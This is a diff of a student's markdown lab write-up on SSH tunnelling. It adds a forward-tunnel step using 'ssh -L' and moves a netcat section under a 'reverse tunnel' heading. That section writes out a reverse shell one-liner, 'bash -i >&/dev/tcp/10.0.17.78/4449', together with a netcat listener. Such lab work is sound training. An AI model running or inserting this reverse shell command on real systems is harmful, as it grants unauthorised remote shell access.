@@ -45,8 +45,12 @@ I took a screenshot of the output of the `index.html` file for the first part of
 Next I started a Python web server with the command `python3 -m http.server 1234`, and then opened a new terminal tab, and attempted to curl my web server, which failed due to the firewall configuration.
 
 ### Part 02 - Creating a forward tunnel
+With my webpage created, I went to create a forward tunnel. To do so, I ran the command `ssh -N -L 0.0.0.0:9111:10.0.17.87:1234 isaiah@10.0.17.87`. This then allowed for me to curl my own local IP address to return a response from the webserver hosted on the remote host. I took a screenshot for my first deliverable:
 
-With my webpage created, I opened a new console tab, and started a netcat listener with the command `nc -nvlp 4449`. I then went to other console where I created my webpage, and I connected to this netcat listener with the command `bash -i >&/dev/tcp/10.0.17.78/4449`. I took a screenshot of the process for my second deliverable:
+<img width="853" height="565" alt="image" src="https://github.com/user-attachments/assets/82165987-615e-49dc-aa16-be19148f8b04" />
+
+### Part 03 - Creating a reverse tunnel
+ I opened a new console tab, and started a netcat listener with the command `nc -nvlp 4449`. I then went to other console where I created my webpage, and I connected to this netcat listener with the command `bash -i >&/dev/tcp/10.0.17.78/4449`. I took a screenshot of the process for my second deliverable:
 
 <img width="1010" height="601" alt="image" src="https://github.com/user-attachments/assets/ff53539a-f53b-4785-ba8d-98aeaa1324b9" />
 
